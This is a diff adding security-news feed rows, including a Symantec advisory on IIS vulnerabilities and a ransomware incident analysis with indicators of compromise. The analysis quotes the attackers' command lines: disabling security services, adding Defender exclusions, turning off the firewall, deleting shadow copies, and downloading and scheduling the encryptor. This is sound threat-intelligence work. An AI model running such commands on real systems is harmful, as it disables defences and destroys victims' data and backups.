@@ -1,4 +1,179 @@
 ID,Story,Date,Category,Vendor,Source,Modules,Type,Title,Link,Context,Full Text
+4a2a949897fa,7cf556ecb84c,2026-12-09 17:39 UTC,"Attacks, Breaches & Threat Intel",Broadcom / Symantec,Google News: Trellix,Endpoint Security; Threat Intelligence,Article,"Emperador Ransomware Gang Uses SystemKiller to Disable Security Software, Symantec Says",https://news.google.com/rss/articles/CBMiO0FVX3lxTFBKNHVxUENTM2oxejNPeDBVTXc0ZjJ2UlB1eDJPQ191VVlmOHJWRUhHcFVja1p5TldzWW1B?oc=5,,
+7bcb3a75e77c,747ae08aa600,2026-12-09 17:36 UTC,Vulnerabilities & Patching,Broadcom / Symantec,Broadcom/Symantec Blog,Server & Workload Protection; Vulnerability Management,Article,NemesIIS and IIS2Bleed: Critical Microsoft IIS Flaws Put Web Servers at Risk,https://www.security.com/threat-intelligence/nemesiis-iis2bleed-iis-vulnerabilities,"The IIS2Bleed researchers said their exploit is not yet public and will be released later, but they published a detailed technical description of the flaw and a recording of...","Why these flaws are so serious
+
+Neither flaw requires credentials. NemesIIS sits in the platform rather than in a particular website, and the researchers who discovered it said it does not depend on a specific application, a non-default configuration or prior access to the server.
+
+IIS2Bleed is limited by some preconditions. The researchers said HTTP/2 or HTTP/3 must be enabled (HTTP/2 is the default for HTTPS sites on IIS 10), and that the web.config route depends on the file having an 8.3 short name, which Windows creates by default on the system volume. Code execution also needs an explicit machineKey in web.config. Keys that ASP.NET generates automatically are stored outside web.config. ASP.NET Core sites are outside the web.config route. The researchers also said a successful over-read can reveal static files of up to 256 KB, including protected files that IIS caches before rejecting an anonymous request, and connection strings held in web.config.
+
+The same over-read can also crash Windows. The researchers said a single unauthenticated request can trigger a bugcheck.
+
+Exploitation status
+
+Microsoft rates NemesIIS “Exploitation More Likely” and proof-of-concept exploit code has already been published. The IIS2Bleed researchers said their exploit is not yet public and will be released later, but they published a detailed technical description of the flaw and a recording of their lab run.
+
+Symantec has already observed mass scanning for vulnerable systems and exploit attempts in the wild.
+
+Who is affected?
+
+For NemesIIS, IIS instances with ASP.NET Framework on Windows Server 2012 to Windows Server 2025 are vulnerable. A server does not need to run a custom ASP.NET site to be affected. Exchange Server and SharePoint Server are also exposed because both use the ASP.NET compilation pipeline.
+
+For IIS2Bleed, all builds are vulnerable, including Windows Server 2022, Windows Server 2025 and Windows 11 24H2Any application serving HTTP/2 through HTTP.sys with range processing can be over-read, whether or not it is IIS.
+
+Patching
+
+Administrators of IIS servers should apply both the Windows and .NET Framework updates from the December release promptly.
+
+Apply the .NET Framework update. This addresses NemesIIS and, according to Zero Day Initiative, covers IIS, Exchange Server and SharePoint Server on the same Windows system.
+
+Apply the Windows update. This addresses IIS2Bleed. The IIS2Bleed researchers listed, from the Microsoft advisory, KB5134635 for Windows Server 2025, KB5133464 for Windows Server 2022 and KB5134640 for Windows Server 2019.
+
+Find every instance. Check for servers running IIS, Exchange Server and SharePoint Server, including systems that are not internet-facing.
+
+Rotate secrets after patching. The IIS2Bleed researchers advised rotating the machineKey once the over-read is closed, because a key rotated while the flaw is still present can be read again. Connection-string passwords and other secrets held in web.config should be changed too. Forms tickets and ViewState protected with the old key stop validating after rotation, and encrypted database values may become unreadable.
+
+Interim mitigations
+
+Searchlight said it developed several mitigation options for NemesIIS that were shared with Cloudflare and Akamai for inclusion in their products, but it did not describe them publicly. For IIS2Bleed, the researchers said disabling HTTP/2 and HTTP/3 is the only interim step that stops the over-read. This is done by setting the EnableHttp2Tls, EnableHttp2Cleartext and EnableHttp3 registry values to 0 under HKLM\SYSTEM\CurrentControlSet\Services\HTTP\Parameters and then rebooting. The change applies to the whole machine and breaks clients that require HTTP/2, such as gRPC. Denying the tilde character in URLs or removing 8.3 short names closes the web.config route but leaves the over-read itself open.
+
+The researchers also gave detection pointers for IIS2Bleed. These include 404 responses in the IIS log for 8.3 names such as WEB~1.CON that are followed by 206 responses to the same client, although short-name 404s alone are not proof of an attack.
+
+Protection
+
+For the latest protection updates, please visit the Symantec Protection Bulletin for further information on NemesIIS and IIS2Bleed."
+90f65870d895,90f65870d895,2026-12-09 11:00 UTC,"Attacks, Breaches & Threat Intel",Broadcom / Symantec,Broadcom/Symantec Blog,Endpoint Security; Network Security; Threat Intelligence,Article,"One Breach, Two Victims: Emperador Ransomware Group Pivots to Sister Company",https://www.security.com/threat-intelligence/emperador-ransomware-pivots-affiliate,"The attackers breached the financial institution first, used what they found there to pivot to the second company, and prepared both for encryption at the same time","Lateral movement and delivery
+
+In the first attack we investigated, the attackers ran commands through scheduled tasks, and the output file names and task names matched those from Impacket-style tooling (smbexec, wmiexec and atexec).
+
+On about 98 machines in that network, the attackers set the LocalAccountTokenFilterPolicy registry value to 1. Most of the changes were made within a four-hour window on October 25. The setting removes a Windows restriction on remote administration by local accounts, so credentials can be reused, including through pass-the-hash, across machines that share a local administrator password.
+
+cmd.exe /C reg add HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System /v LocalAccountTokenFilterPolicy /t REG_DWORD /d 1 /f
+
+The ransomware payload reached machines in two ways. In one, the encryptor was split into chunk files with a .tt extension, which the attackers rebuilt with copy /b. In the other, it was downloaded from an internal staging server with BITSAdmin, a built-in Windows tool whose traffic often passes proxy and application-control rules, or with Certutil.
+
+copy /b C:\ea00.tt+C:\ea01.tt+C:\ea02.tt+[...]+C:\ea12.tt C:\emr.exebitsadmin /transfer j /download /priority high http://[REMOVED]:8098/[REMOVED]/sdsvc.exe C:\Windows\temp\sd2.exe
+
+Tunnels and remote access
+
+The attackers used several tunneling tools, including:
+
+NetBird: a legitimate WireGuard-based mesh VPN that can give an operator persistent, encrypted access that blends in with normal traffic.
+
+Cloudflare tunnels: outbound-only, encrypted access that is hard to block without disrupting legitimate Cloudflare traffic.
+
+Chisel: a public tool for tunneling traffic through a compromised network.
+
+In the two linked attacks, on the financial institution and the high-tech manufacturer, Chisel was staged at both organizations. At the financial institution, the attackers also tested whether machines could reach NetBird and Cloudflare tunneling services and installed a NetBird client on at least one machine.
+
+Signs of AI-assisted tooling
+
+Some of the attackers' scripts showed iterative, versioned development. Relay scripts were redeployed under new names as they were revised, and several variants arrived within seconds of each other. All of the scripts used one machine-readable output format with consistent line prefixes, and the task numbers in their names (for example i246, i279 and i491) increased over time and were shared across both victims, which looks like a work-item counter. This is consistent with AI-assisted tooling or authoring. The scripts contained no comments or leaked prompts, and there was no indication that an autonomous agent carried out the attacks.
+
+Attack chain: intrusions at two affiliated organizations
+
+In November 2026, the attackers compromised a financial institution and an affiliated high-tech manufacturer. The attackers breached the financial institution first, used what they found there to pivot to the second company, and prepared both for encryption at the same time.
+
+The first activity was on November 8, when PowerShell scripts began running as scheduled tasks on two computers (Computer 1 and Computer 2) at the financial institution. Eleven variants ran over the day. Some resolved the hostnames of NetBird and timed connections to it. The others read the computers’ proxy settings and resolved the hostnames of Cloudflare’s tunneling service. The attackers appeared to be testing whether a tunnel to the outside could be built from inside the network, possibly to give them persistent remote access. A PowerShell stager was also launched on Computer 2 with a key file named nbk.txt, which was not available for analysis but may have held a NetBird setup key.
+
+That evening, the attackers began running commands remotely on a third computer (Computer 3). The commands redirected their output to a file in the ADMIN$ share of the local machine, a pattern used by the Impacket wmiexec tool, and ran as children of the Windows Management Instrumentation (WMI) provider host, which is consistent with remote execution using administrator credentials.
+
+cmd.exe /Q /c whoami & hostname & (wmic os get Caption,Version /value | findstr =) 1> \\127.0.0.1\ADMIN$\__1794172592.015529 2>&1
+
+A PowerShell script then profiled Computer 3 and Computer 5, looking for processes and services belonging to security products, finding the domain controllers and testing outbound connectivity. Further scripts probed internal servers and enumerated the domain’s forest, sites and trust relationships. Mapping the trusts and domain controllers of other domains is consistent with the attackers working out where they could move next.
+
+The attackers also began to target an affiliated company. Four days before the ransomware was deployed, a script on Computer 4 tested six usernames with a single password against a GlobalProtect VPN portal and five username and password pairs against the web management login of a PAN-OS firewall. Both belonged to the high-tech manufacturer rather than to the financial institution, which suggests that the attackers had obtained credentials at the first organization and were testing them against the second. A credential harvester followed on Computer 4. It targets browser login data, Data Protection API (DPAPI) keys, PowerShell history, stored configurations of mRemoteNG, FileZilla, Jenkins, Zabbix, and GlobalProtect.
+
+Nothing further occurred for three days. On November 12, RemCom, an open-source tool for running commands on remote computers in the manner of PsExec, and Chisel, a public tunneling tool, was written to Computer 4 and blocked. Chisel then appeared on a computer at the high-tech manufacturer (Computer 8), together with PowerShell scripts that started and checked relay and forwarder scripts. The relay scripts were not recovered, so their function is unknown, but they suggest that the attackers may have been building a relay or port forwarder through Computer 8. The numbers in their names continued the sequence used at the financial institution, which looks like a shared task counter.
+
+Late on November 12, the attackers launched the ransomware payload on multiple computers almost simultaneously. One command ran the AV killer in once mode with the --kill-svc option, which sets security services to disabled and stops them, and created a scheduled task named WUCache to run the Emperador encryptor as SYSTEM:
+
+""cmd.exe"" /C cmd /c start /b CSIDL_WINDOWS\temp\e\systemkiller.exe once --kill-svc & schtasks /create /f /ru SYSTEM /tn WUCache /sc once /st 07:37 /tr ""C:\Windows\Temp\e\encryptor.exe -em full -l [REMOVED] -n true -w true -sd true -t 1468""
+
+The task sets up the encryptor to encrypt files in full, drop the ransom note, set the ransom wallpaper, delete itself afterward and wait 1,468 seconds, about 24 minutes, before starting. Its scheduled start corresponds to the early morning of November 13 local time, as both organizations are in the UTC+8 time zone. Within about a minute of the files appearing on computers, the AV killer and the same encryptor were written to the same folder on two computers at the high-tech manufacturer (Computers 8 and 9), which suggests that the attackers prepared the two organizations for encryption together.
+
+When it ran, the encryptor spawned commands that added Microsoft Defender exclusions for the Temp folders and turned off the Windows firewall:
+
+""powershell"" -WindowStyle Hidden -NonInteractive -NoProfile -Command ""Add-MpPreference -ExclusionPath \"" $env:TEMP\"";Add-MpPreference -ExclusionPath 'C:\Windows\Temp\e'""netsh advfirewall set allprofiles state off
+
+Symantec endpoint products contain robust protections against tampering, including attempts to kill security with vulnerable drivers. The AV killer was blocked by our antivirus engine on all computers at the financial institution where it appeared, and the encryptor’s launch was blocked on all but two.
+
+cmd /C vssadmin.exe Delete Shadows /All /Quiet
+
+Activity at the financial institution continued November 13. On one computer, the attackers saved the SAM, SYSTEM and SECURITY registry hives, which hold local account password hashes, cached domain credentials, and Local Security Authority (LSA) secrets. On another, a script searched the SYSVOL share for credentials for the Integrated Dell Remote Access Controller (iDRAC), which manages Dell servers.
+
+Custom development
+
+The Emperador operators demonstrated that they were skilled operators by not just using an off-the-shelf AV killer as-is. Instead, they created their own tooling by extending a public project with an embedded driver and a large hash-based target list that covered at least 30 security vendors. The same tool was used in all three cases investigated by Threat Hunter.
+
+The attacks on the financial institution and the high-tech manufacturer show how access to one company can easily be turned against another. The attackers appeared to carry credentials from the first network to the second company’s VPN portal and firewall management login. The encryptor and the AV killer then appeared on computers at both organizations within about a minute of each other, and the scheduled start time suggests that encryption at the first organization began in the early morning of November 13 local time. This case perfectly illustrates the risks that organizations face when they share administrator credentials or remote access infrastructure across a corporate group.
+
+Protection
+
+If an IOC is malicious and the file is available to us, Symantec Endpoint products will detect and block that file.
+
+Indicators of Compromise
+
+File indicators
+
+46e1dbba4a2fecc48c5f9208b7af92fb37f5fa2f15a81a82c10b2ea79c838c09 -- emr.exe, empd.exe, emx.exe, sdp2.exe (Emperador ransomware)
+
+697ee40f82162ad7564b783b448d5a5dfcc15831de33cddd259a06b87486e37e -- sdp1.exe (Emperador ransomware)
+
+bda90aee9f42ba50180dba54da51ca2ef626827c04098b327dbfd0f7ef9a1499 -- emrs.exe, emr_s.exe (Emperador ransomware)
+
+f08ebe99b6231af171634a818528d5c5a5ea905168b0a9abfed45d11076ba5c5 -- sd1.exe, sdsvc.exe (Emperador ransomware)
+
+3ff95641a592d3e22361b6ebf3961eb05003dc1405429c2f35fe9c2c576665aa -- encryptor.exe, bnjeuuwwsuq.exe (Emperador ransomware, different hardcoded key)
+
+d336264a61c9931a4309b195b7c438884b3bdb367387ccd9970eb2b8760eda29 -- systemkiller.exe, k1.exe, sk.exe, sk1.exe, sk_write_probe.exe (SystemKiller AV killer)
+
+e7ab5096638ae37fd4aff9fd88246545dc0114c2cfe196315cad697ab266f209 -- ekd.exe (SystemKiller AV killer)
+
+d5764d24e78914ab2a9db6b24e323342d0b37998f43add1a9e49b00992b0d645 -- KSLDriver.sys (Microsoft-signed driver used by SystemKiller)
+
+67efd370b6507d86faccc5dc1e7cae5a292c0bd9d233d057270ab42d1eebd834 -- zz00.tt, ekr00.tt, ka00.tt (ransomware chunk for reassembly)
+
+86270d5238e50291a0d7eee02f8b0ca7d5f46acb12e19193276fbe84be3835e0 -- ea00.tt, emr00.tt, sx00.tt, vc00.tt (ransomware chunk for reassembly)
+
+e548f29d613f1122e3825f9c7df1b9d737ba8762b1601b4cd87712dc7e50174b -- cf1.bin (suspicious file)
+
+e788f829b1a0141a488afb5f82b94f13035623609ca3b83f0c6985919cd9e83b -- wbemprov.exe, chi.exe (Chisel)
+
+0341ea3547026e11c08588cb4b9b6dc9169addc68a593ade7beba57c8a6d9d96 -- GlobalProtect and PAN-OS credential-testing script
+
+9cd466213a2b2e34bc2383376513c029214564965d4a5697aac73a7c7b2c87e5 -- i276probe.ps1 (suspicious file, domain controller and port probe)
+
+09077c552fa94b02c9396b9a2fefa4b8051688b8c6e7b1c22e3ffebd61451444 -- startrelay.ps1 (suspicious file, relay launcher)
+
+347af99d39406f413365f48e25040a46c6df2da6cba7374b87de9450d2fdd704 -- start524b.ps1 (suspicious file, relay launcher)
+
+d26e18cff41a2da66930608ff32af38d32ec9a394e5c26c453167b2a74d7be57 -- start526.ps1 (suspicious file, relay launcher)
+
+a31004863e9a8bcf57cdf3a9a235053b23a4698969554f423715a96d99e1312c -- suspicious file (linked to NetBird and Cloudflare egress-check scheduled task govcyanr)
+
+f854c1ff1d5054cb776f868fd7bde05ea1ae9cbc172d47692a2c29bd4cc45ade -- suspicious file (linked to NetBird and Cloudflare egress-check scheduled task xlgvunlm)
+
+181485298c81ea3f7ae87bb6ed21cb7332095ec61f0564d87c898afaf6ebed30 -- suspicious file (linked to NetBird and Cloudflare egress-check scheduled task gexdenfv)
+
+224855163fdea724362aa6662ae326219e8259966f2cc7e505441d5c6132992e -- suspicious file (linked to NetBird and Cloudflare egress-check scheduled task pnxxehbf)
+
+a1af2240f36f98a03ae1a0640dda065053145f16f74f75bc37d6927f33d5bea7 -- suspicious file (linked to NetBird and Cloudflare egress-check scheduled task vvdfnsmv)
+
+863efda421830bdbead4d1ca075a81a1b7f7a2aca4b66cac4fa56631c6859402 -- suspicious file (linked to NetBird and Cloudflare egress-check scheduled task aqixophx)
+
+3c52d148996a9e666b1906fbb85f7d4690aae8126c1af9d012f56ecb53e90522 -- suspicious file (linked to NetBird and Cloudflare egress-check scheduled task phfptypp)
+
+91fe3f9a08edccae401f318bdfcca90b1307cd72b9652ba2f925af786c0e1ed6 -- suspicious file (linked to NetBird and Cloudflare egress-check scheduled task nmlcquth)
+
+a721db30b9d6df796aa3249aca6e0990da66d9b9da93b8d04c1e6621ec6a68f3 -- suspicious file (linked to NetBird and Cloudflare egress-check scheduled task zbpqcaot)
+
+f9f16a36f2c13b6764aaee0ce8b71fdfd7f277f1501cdaddc729493dafe2fb1f -- suspicious file (linked to NetBird and Cloudflare egress-check scheduled task jjgndecs)
+
+65ec3a21ec039f2c9bf6593eebf4332549650fb53c00281d9629ec3bf706c445 -- suspicious file (linked to NetBird and Cloudflare egress-check scheduled task stfesqme)
+
+Network IOCs
+
+emprdr4p7iwlhpky33tswt3k2qdeljyjcdpoysabudmmrz4z32laexad[.]onion"
 6402c741468d,6402c741468d,2026-11-19 11:00 UTC,"Attacks, Breaches & Threat Intel",Broadcom / Symantec,Broadcom/Symantec Blog,AI Security; Identity Security Posture Management; Data Security Posture Management; Server & Workload Protection,Article,Major African Stock Exchange Targeted in AI-Assisted Attack,https://www.security.com/threat-intelligence/african-stock-exchange-ai-assisted-attack,"In those attacks the group exploited the ProxyShell and ProxyLogon vulnerabilities in public-facing Microsoft Exchange servers to install web shells, and it used a backdoor that...","What the commands revealed
 
 The commands used to run the modules give us an indication of what the attackers targeting this organization were interested in. In the modules’ commands, data is exfiltrated to a DNS server, and there's a sub-domain that changes according to what the command does – such as ‘spid1’ for Host and Process Enumeration and ‘awslocal1’ for Cloud and Devops Hunting, and so on. The functionalities of the modules included:
